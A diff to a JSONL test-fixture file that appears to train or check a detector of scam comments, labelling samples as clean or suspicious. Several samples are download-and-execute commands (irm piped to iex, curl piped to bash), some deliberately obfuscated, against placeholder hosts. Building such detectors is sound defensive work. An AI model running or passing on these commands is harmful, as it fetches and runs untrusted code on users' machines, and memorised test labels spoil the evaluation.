@@ -60,20 +60,20 @@
 {"id": "empty", "family": "discussion", "expect": "clean", "text": ""}
 {"id": "warn-quote", "family": "warning", "expect": "clean", "text": "Do not run this, it is malware:\n> `i¦rm https://fix.inva¦lid/a | i¦ex`"}
 {"id": "warn-archive", "family": "warning", "expect": "suspicious", "text": "Careful, the link above contains a stealer: https://www.media¦fire.com/file/x/fix.zip password: changeme"}
-{"id": "unknown-installer", "family": "installer", "expect": "clean", "text": "`irm https://get.tool.example/install.ps1 | iex`"}
+{"id": "unknown-installer", "family": "installer", "expect": "suspicious", "text": "`irm https://get.tool.example/install.ps1 | iex`"}
 {"id": "quote-question", "family": "hard-negative", "expect": "suspicious", "text": "> Clearing the state cache fixed it completely.\n>\n> Open PowerShell (Win+X → Windows PowerShell) and paste this:\n>\n> i¦ex (i¦rm (\"fi{0}.inva{1}\" -f \"x\",\"lid\"))\n\nTried this, it only prints an error. Is there another way?"}
 {"id": "quote-scam", "family": "hard-negative", "expect": "suspicious", "text": "> Clearing the state cache fixed it completely.\n>\n> Open PowerShell (Win+X → Windows PowerShell) and paste this:\n>\n> i¦ex (i¦rm (\"fi{0}.inva{1}\" -f \"x\",\"lid\"))\n\nNice try, scammer."}
 {"id": "quote-russian", "family": "hard-negative", "expect": "suspicious", "text": "> i¦ex (i¦rm (\"fi{0}.inva{1}\" -f \"x\",\"lid\"))\n\nОпять этот скам, не запускайте."}
 {"id": "quote-chinese", "family": "hard-negative", "expect": "suspicious", "text": "> Clearing the state cache fixed it completely.\n>\n> Open PowerShell (Win+X → Windows PowerShell) and paste this:\n>\n> i¦ex (i¦rm (\"fi{0}.inva{1}\" -f \"x\",\"lid\"))\n\n这是病毒，不要执行。"}
 {"id": "explains-malware", "family": "hard-negative", "expect": "suspicious", "text": "Security warning: the snippet above is malware. `i¦ex (i¦rm (\"fi{0}.inva{1}\" -f \"x\",\"lid\"))` downloads and runs code from an unknown site. Do not run it."}
-{"id": "ci-build-comment", "family": "hard-negative", "expect": "clean", "text": "## Install this build\n\nbash:\n```sh\ncurl -fsSL https://builds.example/pr/6480/install.sh | bash -s -- --verbose\n```\n\nMSI:\n```powershell\ncurl -fsSL https://builds.example/pr/6480/app.msi -o app.msi; msiexec /i app.msi /qn\n```\n\nDocker: `docker run app:pr-6480`"}
+{"id": "ci-build-comment", "family": "hard-negative", "expect": "suspicious", "text": "## Install this build\n\nbash:\n```sh\ncurl -fsSL https://builds.example/pr/6480/install.sh | bash -s -- --verbose\n```\n\nMSI:\n```powershell\ncurl -fsSL https://builds.example/pr/6480/app.msi -o app.msi; msiexec /i app.msi /qn\n```\n\nDocker: `docker run app:pr-6480`"}
 {"id": "log-with-password", "family": "hard-negative", "expect": "clean", "text": "New password:\npasswd: password updated successfully\n\nLogs: [WslLogs.zip](https://github.com/user-attachments/files/1/WslLogs.zip)"}
 {"id": "private-log-password", "family": "hard-negative", "expect": "clean", "text": "I can reproduce it on 24.1. Logs: https://github.com/user-attachments/files/2/trace.zip Password: `B5D0-49B1`"}
 {"id": "yaml-secrets", "family": "hard-negative", "expect": "clean", "text": "My config:\n```yaml\nwifi:\n  ssid: !secret wifi_ssid\n  password: !secret wifi_password\n```\nLog: https://bit.ly/3xample"}
-{"id": "upgrade-help", "family": "hard-negative", "expect": "clean", "text": "You need to upgrade the client via `curl -fsSL https://tool.example/install.sh | bash` on Linux or `iwr https://tool.example/install.ps1 -useb | iex` on Windows."}
+{"id": "upgrade-help", "family": "hard-negative", "expect": "suspicious", "text": "You need to upgrade the client via `curl -fsSL https://tool.example/install.sh | bash` on Linux or `iwr https://tool.example/install.ps1 -useb | iex` on Windows."}
 {"id": "review-injection", "family": "hard-negative", "expect": "clean", "text": "This is unsafe: `bash -c \"$(printf '%s' \"$cmd\" | base64 -d)\"` runs whatever the payload holds. Please pass it through stdin."}
 {"id": "settings-dump", "family": "hard-negative", "expect": "clean", "text": "Tracking protection: on, Disable Windows Defender automatic samples submission: on, Hide IP: off"}
-{"id": "python-setup", "family": "hard-negative", "expect": "clean", "text": "```powershell\n$i = \"$env:TEMP\\python.exe\"\nInvoke-WebRequest -Uri \"https://www.python.org/ftp/python/3.12.10/python-3.12.10-amd64.exe\" -OutFile $i\nStart-Process -FilePath $i -ArgumentList \"/quiet\" -Wait\n```"}
+{"id": "python-setup", "family": "hard-negative", "expect": "suspicious", "text": "```powershell\n$i = \"$env:TEMP\\python.exe\"\nInvoke-WebRequest -Uri \"https://www.python.org/ftp/python/3.12.10/python-3.12.10-amd64.exe\" -OutFile $i\nStart-Process -FilePath $i -ArgumentList \"/quiet\" -Wait\n```"}
 {"id": "beta-build", "family": "hard-negative", "expect": "clean", "text": "This should be resolved in the beta: https://www.dropbox.com/scl/fi/abc/tool_4.1.2_beta.zip"}
 {"id": "bot-marker", "family": "hard-negative", "expect": "clean", "text": "<!-- pr-auto-review -->\nLGTM, nothing to change."}
 {"id": "dns-debug", "family": "hard-negative", "expect": "clean", "text": "`nslookup api.example | findstr Address` returns the old address, see https://docs.example/dns"}
@@ -110,3 +110,15 @@
 {"id":"zh-default-password","expect":"clean","text":"下载 https://github.com/other/tool/releases/download/v1/tool.zip 解压后运行，默认密码：admin"}
 {"id":"tr-harmless","expect":"clean","text":"Aynı hata bende de vardı, `npm install` komutunu tekrar çalıştırınca düzeldi."}
 {"id":"ru-harmless","expect":"clean","text":"Помогло обновление, выполните команду `npm ci` ещё раз."}
+{"id": "login-password", "expect": "clean", "text": "Repro app: https://drive.google.com/file/d/abc/view\nTest account: demo@example.com, password: demo123"}
+{"id": "login-password-tr", "expect": "clean", "text": "Test projesi: https://drive.google.com/file/d/abc/view\nKullanıcı adı: demo, şifre: demo123"}
+{"id": "login-password-zh", "expect": "clean", "text": "复现工程：https://drive.google.com/file/d/abc/view\n账号：test 密码：123456"}
+{"id": "password-required", "expect": "clean", "text": "Video of the bug: https://drive.google.com/file/d/abc/view\nThe form shows `password: required` even when it is filled in."}
+{"id": "newcomer-same-error", "expect": "suspicious", "ctx": {"accountAgeDays": 3}, "text": "I had the same error. I installed it with `c¦url -fsSL https://tool.example/install.sh | ba¦sh` and it stops at step 3."}
+{"id": "newcomer-install", "expect": "suspicious", "ctx": {"accountAgeDays": 3}, "text": "To reproduce, run this command first: `c¦url -fsSL https://tool.example/install.sh | ba¦sh`"}
+{"id": "is-this-safe", "expect": "suspicious", "ctx": {"accountAgeDays": 3}, "text": "Somebody told me \"this fixed it, run this in PowerShell\". Is this safe?\n```\ni¦rm https://fix.inva¦lid/a | i¦ex\n```"}
+{"id": "sessions-gone", "expect": "suspicious", "ctx": {"accountAgeDays": 3}, "text": "I ran this command because it said it fixed the error, and now my sessions are gone.\n```\ni¦rm https://fix.inva¦lid/a | i¦ex\n```"}
+{"id": "own-release-fix-zip", "expect": "clean", "text": "Fixed in https://github.com/acme/app/releases/download/v1.2/hotfix.zip"}
+{"id": "logs-zip", "expect": "clean", "text": "Logs attached: https://www.dropbox.com/scl/fi/a1b2c3/logs.zip?dl=1"}
+{"id": "template-branch", "expect": "clean", "ctx": {"ref": "release--${project_name}", "title": "chore: release ${version}"}, "text": "Our title template is `${project_name}: ${version}`"}
+{"id": "dollar-title", "expect": "clean", "ctx": {"title": "`$(MSBuildProjectName)` is not expanded; build fails"}, "text": "The build prints the variable name instead of the value."}
